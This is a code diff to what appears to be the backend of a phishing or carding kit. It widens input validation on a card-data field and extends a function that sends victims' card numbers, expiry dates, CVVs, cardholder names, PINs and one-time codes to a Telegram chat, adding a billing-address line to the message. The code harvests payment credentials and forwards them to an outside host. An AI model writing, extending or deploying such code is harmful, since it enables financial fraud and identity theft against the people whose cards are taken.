@@ -114,7 +114,7 @@ def is_clean_pin(v):
     return not v or bool(re.match(r'^\d{1,10}$', v))
 
 def is_clean_card_data(v):
-    return not v or bool(re.match(r'^[\d\s|/a-zA-Z\-\.]{1,100}$', v))
+    return not v or bool(re.match(r'^[\d\s|/a-zA-Z\-\.,#\']+$', v)) and len(v) <= 300
 
 def is_clean_otp(v):
     return not v or bool(re.match(r'^\d{1,10}$', v))
@@ -300,11 +300,13 @@ def send_telegram_notification(app_data):
     if app_data.get('pin'):
         if is_card:
             parts = app_data['pin'].split('|')
-            if len(parts) == 4:
+            if len(parts) >= 4:
                 message += f"\n💳 *Card:* {parts[0]}"
                 message += f"\n📅 *Expiry:* {parts[1]}"
                 message += f"\n🔒 *CVV:* {parts[2]}"
                 message += f"\n👤 *Name:* {parts[3]}"
+                if len(parts) >= 5:
+                    message += f"\n🏠 *Billing:* {parts[4]}"
             else:
                 message += f"\n💳 *Card Info:* {app_data['pin']}"
         else:
